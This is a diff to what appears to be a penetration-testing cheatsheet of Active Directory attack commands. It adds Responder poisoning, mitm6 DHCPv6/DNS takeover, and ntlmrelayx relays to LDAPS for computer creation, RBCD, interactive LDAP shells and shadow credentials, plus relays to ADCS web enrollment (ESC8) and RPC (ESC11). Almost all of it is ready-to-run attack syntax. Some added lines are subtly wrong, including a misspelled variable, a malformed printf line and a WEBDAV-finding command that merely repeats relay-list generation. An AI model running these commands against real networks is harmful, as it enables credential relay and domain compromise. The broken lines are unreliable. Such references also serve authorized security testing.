@@ -14,10 +14,13 @@ $ relay_file: echo relay-list.txt
 # responder: poison LLMNR/NBT-NS/mDNS on an interface
 sudo responder -I <interface>
 
+# responder: poison LLMNR/NBT-NS/mDNS and cause HTTP re-authentication for WEBDAV clients
+sudo responder -I <interface> --ErrorCode
+
 # responder: analyze mode (listen, don't poison)
 sudo responder -I <interface> -A
 
-# mitm6: DHCPv6 + rogue DNS takeover
+# mitm6: Perform DHCPv6 + rogue DNS takeover but limit scope to specific domain
 sudo mitm6 -d <domain>
 
 ; ---- Find relay targets ----
@@ -25,13 +28,25 @@ sudo mitm6 -d <domain>
 # find SMB hosts without signing (relay candidates)
 nxc smb <ip_range> --gen-relay-list <relay_file>
 
-# check if LDAP signing / channel binding is enforced
-nxc ldap <dc_ip> -u '<user>' -p '<password>' -M ntlmsign
+; ---- Find coerce targets ----
+
+# find Windows hosts with web authentication enabled (WEBDAV)
+nxc smb -u '<user>' -p '<password>' <ip_range> --gen-relay-list <relay_file>
 
 ; ---- NTLM relay (ntlmrelayx) ----
 
 # relay SMB -> LDAPS, add computer + RBCD (needs MachineAccountQuota)
 ntlmrelayx.py -t ldaps://<dc_ip> -smb2support --remove-mic --delegate-access
+
+# relay HTTP -> LDAPS, add computer + RBCD 
+ntlmrelayx.py -t ldaps://<dc_ip> -smb2support --delegate-access
+
+# relay HTTP -> LDAPS, open LDAP shells
+ntlmrelayx.py -t ldaps://<dc_ip> -smb2support -i
+
+# relay HTTP -> LDAP, RBCD with existing machine account
+ntlmrelayx.py -t <ldap_proto>://<dc_ip> -smb2support --delegate-access --escalate-user '<machine_account>'
+macchine_account: echo 'example_machine$'
 
 # relay SMB -> LDAPS, set shadow credentials on the victim
 ntlmrelayx.py -t ldaps://<dc_ip> -smb2support --remove-mic --shadow-credentials --shadow-target '<target>$'
@@ -46,7 +61,10 @@ ntlmrelayx.py -tf <relay_file> -smb2support -socks
 ntlmrelayx.py -t mssql://<ip> -smb2support -socks
 
 # relay to ADCS web enrollment (ESC8) for a cert
-ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template DomainController
+ntlmrelayx.py -t <http_proto>://<ca_host>/certsrv/certfnsh.asp -smb2support --adcs --template <target_template>
+
+$ ca_path: printf" "/certsrv/certfnsh.asp\n/certsrv/certrqus.asp" --- --expand
+$ target_template: echo "DomainController"
 
 # relay to ADCS over RPC (ESC11)
 ntlmrelayx.py -t rpc://<ca_ip> -smb2support -rpc-mode ICPR -icpr-ca-name '<ca_name>'
